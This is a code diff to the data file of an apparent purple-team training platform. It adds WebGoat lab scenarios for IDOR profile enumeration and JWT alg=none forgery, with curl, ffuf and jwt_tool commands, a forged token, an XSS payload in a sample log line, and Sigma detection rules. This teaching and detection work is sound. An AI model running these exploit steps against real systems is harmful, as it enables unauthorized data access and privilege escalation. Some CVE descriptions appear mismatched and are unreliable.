@@ -128,6 +128,18 @@ const TRAVERSAL_HOW = [
   "With no path validation, an attacker can supply ../../../../etc/passwd to traverse up from the web root (/var/www/html/vulnerabilities/fi/) to the filesystem root and read arbitrary files.",
 ].join("\n");
 
+const IDOR_HOW = [
+  "WebGoat exposes a REST profile endpoint (/WebGoat/IDOR/profile/{userId}) that returns employee records directly by numeric user ID without verifying whether the authenticated session owns that record.",
+  "",
+  "By intercepting the request and incrementing the path parameter (2342384 → 2342388), an attacker enumerates and exfiltrates sensitive profiles belonging to other users.",
+].join("\n");
+
+const JWT_HOW = [
+  "WebGoat validates JSON Web Tokens on administrative actions without enforcing an allowed asymmetric algorithm.",
+  "",
+  'By decoding the token header, changing "alg" from "HS512" to "none", elevating "admin": true in the payload, and stripping the signature segment, the server accepts the unsigned token as an administrator session.',
+].join("\n");
+
 export const attackScenarios: AttackScenario[] = [
   {
     id: 'atk_sqli',
@@ -564,6 +576,166 @@ export const attackScenarios: AttackScenario[] = [
       },
     ],
   },
+  {
+    id: 'atk_idor',
+    title: 'Broken Access Control \u2014 IDOR Enumeration',
+    shortDescription: 'Exploit an Insecure Direct Object Reference in WebGoat to enumerate and read confidential employee profiles.',
+    category: 'Access Control',
+    difficulty: 'Intermediate',
+    targetLabId: 'lab_03',
+    mitreTactic: 'Discovery',
+    mitreTechniqueId: 'T1087.002',
+    mitreTechniqueName: 'Account Discovery: Domain Account',
+    estimatedDuration: '~35 seconds',
+    learningObjectives: [
+      'Identify missing object-level authorization checks on REST endpoints',
+      'Understand horizontal privilege escalation via predictable numeric identifiers',
+      'Spot sequential object enumeration patterns in web access logs',
+    ],
+    prerequisites: [
+      'Understanding of REST APIs and HTTP GET parameters',
+      'Familiarity with session cookies and authorization vs authentication',
+    ],
+    howItWorks: IDOR_HOW,
+    defensiveCountermeasures: [
+      'Enforce server-side object ownership checks on every API resource request',
+      'Use non-guessable UUIDv4 identifiers instead of sequential integers',
+      'Implement rate limiting and anomaly detection for sequential ID enumeration',
+      'Return HTTP 403/404 uniformly for unauthorized resource access',
+    ],
+    cveReferences: [
+      'CVE-2023-28432 \u2014 MinIO information disclosure via unauthenticated endpoint',
+      'CVE-2022-22965 \u2014 Authorization bypass patterns in enterprise Java REST APIs',
+    ],
+    toolsUsed: ['ffuf', 'curl'],
+    attackPhases: [
+      {
+        phase: 1,
+        name: 'Reconnaissance',
+        description: 'Inspect the authenticated profile request and note the predictable numeric userId path parameter.',
+        terminalCommand: 'curl -s -b "JSESSIONID=webgoat_sess" http://172.18.0.4:8080/WebGoat/IDOR/profile/2342384',
+        terminalOutput: [
+          '{ "userId": "2342384", "name": "Tom Cat", "role": "employee", "salary": "$54,000" }',
+          '[i] Endpoint uses sequential 7-digit integer identifier without ownership header',
+        ].join('\n'),
+        duration: 2,
+      },
+      {
+        phase: 2,
+        name: 'Exploitation',
+        description: 'Fuzz nearby user IDs with ffuf to access another employee profile without authorization.',
+        terminalCommand: 'ffuf -u http://172.18.0.4:8080/WebGoat/IDOR/profile/FUZZ -w id_range.txt -b "JSESSIONID=webgoat_sess" -mc 200',
+        terminalOutput: [
+          '2342384 [Status: 200, Size: 118]',
+          '2342388 [Status: 200, Size: 142]',
+          '',
+          '[\u2713] Unauthorized profile discovered at /WebGoat/IDOR/profile/2342388',
+        ].join('\n'),
+        duration: 2,
+      },
+      {
+        phase: 3,
+        name: 'Post-Exploitation',
+        description: 'Extract the confidential executive profile data returned for userId 2342388.',
+        terminalCommand: 'curl -s -b "JSESSIONID=webgoat_sess" http://172.18.0.4:8080/WebGoat/IDOR/profile/2342388',
+        terminalOutput: [
+          '{ "userId": "2342388", "name": "Buffalo Bill", "role": "vp_security", "salary": "$245,000" }',
+          '[\u2713] Horizontal privilege escalation confirmed \u2014 PII and compensation exposed',
+        ].join('\n'),
+        duration: 2,
+      },
+      {
+        phase: 4,
+        name: 'Evidence Collection',
+        description: 'Inspect WebGoat access logs for rapid sequential ID requests from a fuzzing user-agent.',
+        terminalCommand: 'docker logs purplelab_webgoat --since 2m 2>&1 | grep "IDOR/profile"',
+        terminalOutput: [
+          'GET /WebGoat/IDOR/profile/2342388 HTTP/1.1 200 142 "Fuzz Faster U Fool"',
+          '[i] Sequential ID enumeration pattern captured for Sigma correlation',
+        ].join('\n'),
+        duration: 2,
+      },
+    ],
+  },
+  {
+    id: 'atk_jwt',
+    title: 'JWT Signature Bypass & Admin Escalation',
+    shortDescription: 'Forge an unsigned JWT token with "alg":"none" against WebGoat to escalate privileges to administrator.',
+    category: 'Privilege Escalation',
+    difficulty: 'Advanced',
+    targetLabId: 'lab_03',
+    mitreTactic: 'Defense Evasion',
+    mitreTechniqueId: 'T1550.001',
+    mitreTechniqueName: 'Use Alternate Authentication Material: Application Access Token',
+    estimatedDuration: '~40 seconds',
+    learningObjectives: [
+      'Understand JWT structure (Header.Payload.Signature) and signature verification flaws',
+      'Demonstrate the classic alg=none downgrade vulnerability',
+      'Recognize forged or unsigned JWT abuse indicators in application logs',
+    ],
+    prerequisites: [
+      'Basic knowledge of Base64URL encoding',
+      'Familiarity with stateless JSON Web Token authentication',
+    ],
+    howItWorks: JWT_HOW,
+    defensiveCountermeasures: [
+      'Explicitly pin the expected verification algorithm (e.g., HS256/RS256) server-side and reject alg=none',
+      'Validate token claims (exp, iss, aud) before trusting payload roles',
+      'Rotate signing keys regularly and log signature validation anomalies',
+    ],
+    cveReferences: [
+      'CVE-2015-9235 \u2014 jsonwebtoken alg=none signature bypass',
+      'CVE-2022-23529 \u2014 Improper JWT secret validation leading to token forgery',
+    ],
+    toolsUsed: ['jwt_tool', 'curl'],
+    attackPhases: [
+      {
+        phase: 1,
+        name: 'Reconnaissance',
+        description: 'Decode the issued session JWT to inspect algorithm and privilege claims.',
+        terminalCommand: 'jwt_tool eyJhbGciOiJIUzUxMiJ9.eyJhZG1pbiI6ImZhbHNlIiwidXNlciI6IlRvbSJ9.sig',
+        terminalOutput: [
+          'Header:  {"alg": "HS512"}',
+          'Payload: {"admin": "false", "user": "Tom"}',
+          '[i] Admin privilege is controlled directly by a client-carried JWT claim',
+        ].join('\n'),
+        duration: 2,
+      },
+      {
+        phase: 2,
+        name: 'Exploitation',
+        description: 'Craft an unsigned token setting "alg":"none" and "admin":"true".',
+        terminalCommand: 'jwt_tool -X a -pc admin -pv true eyJhbGciOiJIUzUxMiJ9.eyJhZG1pbiI6ImZhbHNlIiwidXNlciI6IlRvbSJ9.sig',
+        terminalOutput: [
+          'Forged Token: eyJhbGciOiJub25lIn0.eyJhZG1pbiI6InRydWUiLCJ1c2VyIjoiVG9tIn0.',
+          '[\u2713] Signature stripped and alg set to "none"',
+        ].join('\n'),
+        duration: 2,
+      },
+      {
+        phase: 3,
+        name: 'Post-Exploitation',
+        description: 'Submit the forged token to WebGoat admin endpoint to execute privileged reset action.',
+        terminalCommand: 'curl -s -X POST http://172.18.0.4:8080/WebGoat/JWT/final/delete?token=eyJhbGciOiJub25lIn0.eyJhZG1pbiI6InRydWUiLCJ1c2VyIjoiVG9tIn0.',
+        terminalOutput: [
+          '{ "lessonCompleted": true, "feedback": "Admin privileges accepted via unsigned JWT!" }',
+          '[\u2713] Privilege escalation successful',
+        ].join('\n'),
+        duration: 2,
+      },
+      {
+        phase: 4,
+        name: 'Evidence Collection',
+        description: 'Capture WebGoat logs highlighting unsigned JWT acceptance.',
+        terminalCommand: 'docker logs purplelab_webgoat --since 2m 2>&1 | grep -i "JWT"',
+        terminalOutput: [
+          'POST /WebGoat/JWT/final/delete?alg=none HTTP/1.1 200 94',
+          '[!] Unsigned JWT token accepted on administrative endpoint',
+        ].join('\n'),
+        duration: 2,
+      },
+    ],
+  },
 ];
 
 // ─── Log Entries (Apache Combined Log Format) ────────────
@@ -663,15 +835,15 @@ export const initialLogs: LogEntry[] = [
     timestamp: '2026-07-25 18:30:14.001',
     labId: 'lab_01',
     sourceIp: '172.18.0.1',
-    rawLine: '172.18.0.1 - - [25/Jul/2026:18:30:14 +0000] "POST /api/Feedbacks/ HTTP/1.1" 201 284 "-" "curl/8.1.2"',
+    rawLine: '172.18.0.1 - - [25/Jul/2026:18:30:14 +0000] "POST /api/Feedbacks/?comment=<iframe src=javascript:alert(1)> HTTP/1.1" 201 284 "-" "curl/8.1.2"',
     requestMethod: 'POST',
-    requestPath: '/api/Feedbacks/',
+    requestPath: '/api/Feedbacks/?comment=<iframe src=javascript:alert(1)>',
     statusCode: 201,
     responseSize: 284,
     userAgent: 'curl/8.1.2',
     logLevel: 'WARN',
     isMalicious: true,
-    iocAnnotation: 'Feedback endpoint accepted HTML content. The stored payload will execute as XSS when the page is rendered.',
+    iocAnnotation: 'Feedback endpoint accepted HTML content (<iframe / javascript:). The stored payload will execute as XSS when the page is rendered.',
   },
   {
     id: 'log_008',
@@ -751,10 +923,42 @@ export const initialRules: DetectionRule[] = [
     description: 'Detects high-frequency failed login attempts from a single source IP, indicating an automated credential brute force attack using tools like Hydra or Burp Intruder.',
     mitreTechniqueId: 'T1110.001',
     logsource: 'webserver / apache',
-    sigmaYaml: 'title: HTTP Brute Force - High Rate Auth Failures\nid: 7c8d9e0f-2a3b-4c5d-e6f7-8a9b0c1d2e3f\nstatus: stable\nauthor: PurpleLab Detection Team\ndate: 2026/02/15\nlogsource:\n  category: webserver\n  product: apache\ndetection:\n  selection:\n    cs-uri|contains:\n      - "/login"\n      - "/auth"\n      - "/signin"\n    sc-status: 200\n    cs-useragent|contains:\n      - "Hydra"\n      - "Medusa"\n      - "Burp"\n  condition: selection | count(cs-uri) by src-ip > 20\ntimeframe: 60s\nfalsepositives:\n  - Monitoring tools performing health checks\n  - Load testing with authentication endpoints\nlevel: medium\ntags:\n  - attack.credential_access\n  - attack.t1110.001',
+    sigmaYaml: 'title: HTTP Brute Force - High Rate Auth Failures\nid: 7c8d9e0f-2a3b-4c5d-e6f7-8a9b0c1d2e3f\nstatus: stable\nauthor: PurpleLab Detection Team\ndate: 2026/02/15\nlogsource:\n  category: webserver\n  product: apache\ndetection:\n  selection_uri:\n    cs-uri|contains:\n      - "/login"\n      - "/auth"\n      - "/signin"\n  selection_ua:\n    cs-useragent|contains:\n      - "Hydra"\n      - "Medusa"\n      - "Burp"\n  condition: selection_uri and selection_ua\nfalsepositives:\n  - Monitoring tools performing health checks\n  - Load testing with authentication endpoints\nlevel: medium\ntags:\n  - attack.credential_access\n  - attack.t1110.001',
     enabled: true,
     hitCount: 65,
     falsepositives: ['Monitoring tools performing health checks', 'Load testing'],
+  },
+  {
+    id: 'sigma_idor_01',
+    title: 'IDOR Profile Enumeration via Fuzzing Tool',
+    status: 'stable',
+    category: 'Access Control',
+    severity: 'HIGH',
+    author: 'PurpleLab Detection Team',
+    date: '2026-03-04',
+    description: 'Detects automated sequential enumeration of WebGoat IDOR profile endpoints from fuzzing tools such as ffuf or gobuster.',
+    mitreTechniqueId: 'T1087.002',
+    logsource: 'webserver / springboot',
+    sigmaYaml: 'title: IDOR Profile Enumeration via Fuzzing Tool\nid: 9a1b2c3d-4e5f-6a7b-8c9d-0e1f2a3b4c5d\nstatus: stable\nauthor: PurpleLab Detection Team\ndate: 2026/03/04\nlogsource:\n  category: webserver\n  product: springboot\ndetection:\n  selection_uri:\n    cs-uri|contains:\n      - "/WebGoat/IDOR/profile/"\n  selection_ua:\n    cs-useragent|contains:\n      - "ffuf"\n      - "Fuzz Faster"\n      - "gobuster"\n  condition: selection_uri and selection_ua\nfalsepositives:\n  - Authorized API integration tests\nlevel: high\ntags:\n  - attack.discovery\n  - attack.t1087.002',
+    enabled: true,
+    hitCount: 9,
+    falsepositives: ['Authorized API integration tests'],
+  },
+  {
+    id: 'sigma_jwt_01',
+    title: 'Unsigned JWT (alg=none) Privilege Escalation Attempt',
+    status: 'stable',
+    category: 'Privilege Escalation',
+    severity: 'CRITICAL',
+    author: 'PurpleLab Detection Team',
+    date: '2026-03-10',
+    description: 'Detects requests carrying unsigned JWT tokens (alg=none / eyJhbGciOiJub25l) targeting privileged JWT endpoints.',
+    mitreTechniqueId: 'T1550.001',
+    logsource: 'webserver / springboot',
+    sigmaYaml: 'title: Unsigned JWT (alg=none) Privilege Escalation Attempt\nid: 4d5e6f7a-8b9c-0d1e-2f3a-4b5c6d7e8f9a\nstatus: stable\nauthor: PurpleLab Detection Team\ndate: 2026/03/10\nlogsource:\n  category: webserver\n  product: springboot\ndetection:\n  selection_uri:\n    cs-uri-query|contains:\n      - "eyJhbGciOiJub25l"\n      - "alg=none"\n  selection_ua:\n    cs-useragent|contains:\n      - "jwt_tool"\n  condition: selection_uri or selection_ua\nfalsepositives:\n  - JWT unit tests using mock unsigned tokens\nlevel: critical\ntags:\n  - attack.defense_evasion\n  - attack.t1550.001',
+    enabled: true,
+    hitCount: 5,
+    falsepositives: ['JWT unit tests using mock unsigned tokens'],
   },
 ];
 
@@ -926,6 +1130,22 @@ export const mitreTechniquesList: MitreTechnique[] = [
     detectionGuidance: 'Monitor web logs for path traversal sequences (../) and access to sensitive file paths (/etc/passwd, config files).',
     platformCoverage: true, attackCount: 1, ruleCount: 1,
     url: 'https://attack.mitre.org/techniques/T1005/',
+  },
+  {
+    id: 'T1087.002', name: 'Account Discovery: Domain Account',
+    tactic: 'Discovery',
+    description: 'Adversaries may enumerate user profiles and account identifiers exposed through broken object-level authorization APIs.',
+    detectionGuidance: 'Alert on rapid sequential API path enumeration and fuzzing user-agents targeting profile endpoints.',
+    platformCoverage: true, attackCount: 0, ruleCount: 1,
+    url: 'https://attack.mitre.org/techniques/T1087/002/',
+  },
+  {
+    id: 'T1550.001', name: 'Application Access Token',
+    tactic: 'Defense Evasion',
+    description: 'Adversaries may forge or replay unsigned application access tokens (such as alg=none JWTs) to bypass authentication and elevate privileges.',
+    detectionGuidance: 'Inspect authorization headers and JWT query tokens for alg=none headers and mismatched token signatures.',
+    platformCoverage: true, attackCount: 0, ruleCount: 1,
+    url: 'https://attack.mitre.org/techniques/T1550/001/',
   },
   {
     id: 'T1078', name: 'Valid Accounts',
